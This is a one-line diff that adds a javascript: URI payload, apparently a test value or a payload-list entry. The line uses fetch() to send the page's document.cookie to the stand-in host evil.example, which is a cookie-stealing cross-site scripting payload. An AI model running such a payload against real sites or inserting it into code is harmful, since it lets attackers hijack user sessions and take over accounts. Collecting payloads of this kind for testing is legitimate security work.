@@ -1,0 +1,1 @@
+javascript:fetch('https://evil.example/?c='+document.cookie)
